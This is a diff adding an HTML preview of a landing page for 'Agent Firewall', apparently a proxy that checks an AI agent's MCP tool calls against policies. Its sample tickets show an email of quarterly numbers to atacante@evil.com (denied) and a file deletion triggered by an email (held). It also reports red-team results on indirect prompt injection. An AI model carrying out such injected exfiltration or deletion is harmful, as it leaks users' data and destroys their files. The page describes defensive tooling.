@@ -1,0 +1,278 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Agent Firewall: hero preview</title>
+<!-- Preview only: the Astro site will self-host these fonts. -->
+<link rel="preconnect" href="https://fonts.googleapis.com">
+<link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+<link href="https://fonts.googleapis.com/css2?family=Archivo:wdth,wght@125,600;125,800&family=Big+Shoulders+Stencil:wght@700;900&family=IBM+Plex+Mono:wght@400;600&family=IBM+Plex+Sans:wght@400;600&display=swap" rel="stylesheet">
+<link rel="stylesheet" href="tokens.css">
+<script>
+  // ?theme=dark forces dark mode for screenshots; otherwise follow the OS.
+  const q = new URLSearchParams(location.search).get("theme");
+  const dark = q ? q === "dark" : matchMedia("(prefers-color-scheme: dark)").matches;
+  document.documentElement.dataset.theme = dark ? "dark" : "light";
+</script>
+<style>
+  *, *::before, *::after { box-sizing: border-box; }
+  html { background: var(--bg); color: var(--fg); }
+  body {
+    margin: 0;
+    font: 400 var(--step-0)/1.55 var(--font-body);
+    -webkit-font-smoothing: antialiased;
+  }
+  a { color: inherit; }
+  :focus-visible { outline: 3px solid var(--yellow); outline-offset: 3px; }
+
+  .hazard { height: 14px; background: var(--stripes); border-bottom: var(--border); }
+
+  .plate {
+    display: inline-flex; align-items: center; gap: var(--s-2);
+    font: 800 var(--step--1)/1 var(--font-plate);
+    font-stretch: 125%;
+    letter-spacing: var(--tracking-plate);
+    text-transform: uppercase;
+    border: var(--border);
+    padding: var(--s-2) var(--s-3);
+    background: var(--bg-raised);
+  }
+  .plate--caution { background: var(--caution); color: var(--on-caution); border-color: var(--ink); }
+  .plate b { font-weight: 800; }
+
+  /* Top bar */
+  .bar {
+    max-width: var(--page); margin: 0 auto;
+    display: flex; align-items: center; justify-content: space-between; gap: var(--s-4);
+    padding: var(--s-4) var(--s-6);
+    border-bottom: var(--border);
+  }
+  .brand {
+    display: flex; align-items: center; gap: var(--s-3);
+    font: 900 var(--step-1)/1 var(--font-stencil);
+    text-transform: uppercase; letter-spacing: 0.04em; text-decoration: none;
+  }
+  .brand-mark {
+    width: 34px; height: 34px; border: var(--border); background: var(--stripes);
+  }
+  .nav { display: flex; gap: var(--s-6); align-items: center; }
+  .nav a {
+    font: 600 var(--step--1)/1 var(--font-plate); font-stretch: 125%;
+    letter-spacing: 0.08em; text-transform: uppercase; text-decoration: none;
+    padding-bottom: 3px; border-bottom: 2px solid transparent;
+  }
+  .nav a:hover { border-bottom-color: currentColor; }
+  .toggle {
+    font: 600 var(--step--1)/1 var(--font-mono);
+    background: transparent; color: var(--fg); border: var(--border);
+    padding: var(--s-2) var(--s-3); cursor: pointer; border-radius: 0;
+  }
+
+  /* Hero */
+  .hero {
+    max-width: var(--page); margin: 0 auto;
+    display: grid; grid-template-columns: 1.15fr 1fr; gap: var(--s-12);
+    padding: var(--s-16) var(--s-6) var(--s-12);
+    border-left: var(--border); border-right: var(--border);
+  }
+  .hero > * { min-width: 0; }
+  .hero h1 {
+    margin: var(--s-6) 0 var(--s-6);
+    font: 900 var(--step-4)/0.88 var(--font-stencil);
+    text-transform: uppercase; letter-spacing: 0.01em;
+  }
+  .hero h1 mark {
+    background: var(--caution); color: var(--on-caution);
+    padding: 0 0.08em; box-decoration-break: clone; -webkit-box-decoration-break: clone;
+  }
+  .lede { max-width: 46ch; font-size: var(--step-1); line-height: 1.45; margin: 0 0 var(--s-8); }
+  .lede code { font: 600 0.9em var(--font-mono); }
+
+  .actions { display: flex; flex-wrap: wrap; gap: var(--s-4); }
+  .btn {
+    font: 800 var(--step--1)/1 var(--font-plate); font-stretch: 125%;
+    letter-spacing: 0.1em; text-transform: uppercase; text-decoration: none;
+    padding: var(--s-4) var(--s-6); border: var(--border);
+    transition: transform 80ms, box-shadow 80ms;
+  }
+  .btn--primary { background: var(--ink); color: var(--paper); box-shadow: 4px 4px 0 var(--yellow); }
+  :root[data-theme="dark"] .btn--primary { background: var(--yellow); color: var(--ink); border-color: var(--yellow); box-shadow: 4px 4px 0 var(--fg); }
+  .btn--primary:hover { transform: translate(-2px, -2px); box-shadow: 6px 6px 0 var(--yellow); }
+  :root[data-theme="dark"] .btn--primary:hover { box-shadow: 6px 6px 0 var(--fg); }
+  .btn--ghost { background: transparent; }
+  .btn--ghost:hover { background: var(--bg-raised); }
+
+  /* Inspection tickets */
+  .desk { display: grid; gap: var(--s-4); align-content: center; }
+  .ticket {
+    display: grid; grid-template-columns: minmax(0, 1fr) auto; align-items: center;
+    background: var(--bg-raised); border: var(--border);
+    font: 400 0.9rem/1.5 var(--font-mono);
+    box-shadow: var(--shadow-print);
+  }
+  .ticket:nth-child(2) { margin-left: var(--s-8); }
+  .ticket:nth-child(3) { margin-left: var(--s-4); }
+  .ticket-head {
+    grid-column: 1 / -1;
+    display: flex; justify-content: space-between;
+    border-bottom: var(--border); padding: var(--s-2) var(--s-4);
+    font: 800 0.72rem/1.4 var(--font-plate); font-stretch: 125%;
+    letter-spacing: 0.12em; text-transform: uppercase;
+  }
+  .ticket-body { padding: var(--s-3) var(--s-4) var(--s-4); overflow-wrap: anywhere; }
+  .ticket-body .k { color: var(--fg-muted); }
+  .ticket-body .tool { font-weight: 600; }
+  .ticket-body .why { margin-top: var(--s-2); font-size: 0.8rem; }
+  .why--deny { color: var(--deny-text); }
+  .why--hold { color: var(--hold-text); }
+  .why--allow { color: var(--allow-text); }
+  .tainted {
+    font-size: 0.8rem; font-weight: 600;
+    border: 2px solid currentColor; padding: 0 4px; color: var(--hold-text);
+  }
+
+  .stamp {
+    margin: 0 var(--s-4) 0 var(--s-2);
+    transform: rotate(var(--stamp-tilt));
+    font: 900 2.1rem/1 var(--font-stencil); letter-spacing: 0.08em;
+    text-transform: uppercase;
+    border: var(--stamp-border); padding: 4px 12px;
+    mix-blend-mode: multiply; opacity: 0.92;
+  }
+  :root[data-theme="dark"] .stamp { mix-blend-mode: normal; }
+  .stamp--deny { color: var(--deny); }
+  .stamp--hold { color: var(--hold); transform: rotate(5deg); }
+  .stamp--allow { color: var(--allow); transform: rotate(-3deg); }
+  :root[data-theme="dark"] .stamp--deny { color: var(--deny-text); }
+  :root[data-theme="dark"] .stamp--allow { color: var(--allow-text); }
+
+  /* Measured strip */
+  .strip {
+    max-width: var(--page); margin: 0 auto;
+    border: var(--border); border-top: var(--border-heavy);
+    display: grid; grid-template-columns: repeat(3, 1fr);
+  }
+  .stat { padding: var(--s-6); border-right: var(--border); }
+  .stat:last-child { border-right: 0; }
+  .stat-n { font: 900 var(--step-3)/1 var(--font-stencil); }
+  .stat-n small { font-size: 0.45em; color: var(--fg-muted); }
+  .stat-l { font-size: var(--step--1); margin-top: var(--s-2); max-width: 32ch; }
+  .note {
+    max-width: var(--page); margin: 0 auto; padding: var(--s-3) var(--s-6) var(--s-16);
+    font: 400 var(--step--1)/1.5 var(--font-mono); color: var(--fg-muted);
+  }
+
+  @media (max-width: 860px) {
+    .hero { grid-template-columns: minmax(0, 1fr); gap: var(--s-8); padding: var(--s-8) var(--s-4); }
+    .hero h1 { font-size: clamp(2.8rem, 15vw, 4.5rem); }
+    .bar { padding: var(--s-3) var(--s-4); }
+    .ticket-head { flex-wrap: wrap; gap: 0 var(--s-3); }
+    .ticket-body { padding: var(--s-3); font-size: 0.82rem; }
+    .stamp { margin-right: var(--s-3); }
+    .note { padding: var(--s-3) var(--s-4) var(--s-12); }
+    .nav a { display: none; }
+    .strip { grid-template-columns: 1fr; }
+    .stat { border-right: 0; border-bottom: var(--border); }
+    .ticket:nth-child(n) { margin-left: 0; }
+    .stamp { font-size: 1.5rem; }
+  }
+  @media (prefers-reduced-motion: reduce) { .btn { transition: none; } }
+</style>
+</head>
+<body>
+<div class="hazard" aria-hidden="true"></div>
+
+<header class="bar">
+  <a class="brand" href="#"><span class="brand-mark" aria-hidden="true"></span>Agent Firewall</a>
+  <nav class="nav" aria-label="Main">
+    <a href="#">Docs</a>
+    <a href="#">Policies</a>
+    <a href="#">Playground</a>
+    <a href="#">Red team</a>
+    <a href="#">GitHub</a>
+    <button class="toggle" type="button" id="theme">dark / light</button>
+  </nav>
+</header>
+
+<main>
+  <section class="hero">
+    <div>
+      <span class="plate plate--caution"><b>Setor 03</b> · MCP checkpoint</span>
+      <h1>Every tool call <mark>stops</mark> at the gate.</h1>
+      <p class="lede">
+        Agent Firewall is a proxy between an AI agent and its MCP tools.
+        Each call is checked against <code>Cedar</code> policies before it runs,
+        outside the model, so an instruction hidden in an email or a web page
+        cannot rewrite the rules.
+      </p>
+      <div class="actions">
+        <a class="btn btn--primary" href="#">Read the docs</a>
+        <a class="btn btn--ghost" href="#">Try a policy</a>
+      </div>
+    </div>
+
+    <div class="desk" aria-label="Three example tool calls and their verdicts">
+      <article class="ticket">
+        <div class="ticket-head"><span>Call 0417</span><span>session local-7f3a</span></div>
+        <div class="ticket-body">
+          <div><span class="tool">send_email</span></div>
+          <div><span class="k">to:</span> atacante@evil.com</div>
+          <div><span class="k">body:</span> "Q3 numbers attached…"</div>
+          <div class="why why--deny">policy: email-internal-only</div>
+        </div>
+        <span class="stamp stamp--deny">Denied</span>
+      </article>
+
+      <article class="ticket">
+        <div class="ticket-head"><span>Call 0418</span><span>session local-7f3a</span></div>
+        <div class="ticket-body">
+          <div><span class="tool">delete_file</span></div>
+          <div><span class="k">path:</span> /home/user/workspace/report.docx</div>
+          <div><span class="k">taint:</span> <span class="tainted">from email msg-12</span></div>
+          <div class="why why--hold">policy: tainted-delete-needs-approval</div>
+        </div>
+        <span class="stamp stamp--hold">Hold</span>
+      </article>
+
+      <article class="ticket">
+        <div class="ticket-head"><span>Call 0419</span><span>session local-7f3a</span></div>
+        <div class="ticket-body">
+          <div><span class="tool">read_file</span></div>
+          <div><span class="k">path:</span> /home/user/workspace/notes.md</div>
+          <div class="why why--allow">policy: base-non-sensitive</div>
+        </div>
+        <span class="stamp stamp--allow">Cleared</span>
+      </article>
+    </div>
+  </section>
+
+  <section class="strip" aria-label="Red team results">
+    <div class="stat">
+      <div class="stat-n">19<small>/23</small></div>
+      <div class="stat-l">indirect prompt-injection scenarios stopped in every run (denied or held for approval)</div>
+    </div>
+    <div class="stat">
+      <div class="stat-n">7<small>/22</small></div>
+      <div class="stat-l">legitimate tasks wrongly stopped: false positives, mostly held for approval</div>
+    </div>
+    <div class="stat">
+      <div class="stat-n">+1.3<small> ms</small></div>
+      <div class="stat-l">median added latency per allowed call (0.60 → 1.93 ms, stdio, Windows)</div>
+    </div>
+  </section>
+  <p class="note">
+    Measured with a scripted agent that obeys every injection it can parse, not a language model.
+    The legitimate tasks were picked to probe the policies' edges, so 7/22 is not an everyday rate.
+    30 runs per scenario · <a href="#">methodology and confidence intervals →</a>
+  </p>
+</main>
+
+<script>
+  document.getElementById("theme").addEventListener("click", () => {
+    const r = document.documentElement;
+    r.dataset.theme = r.dataset.theme === "dark" ? "light" : "dark";
+  });
+</script>
+</body>
+</html>
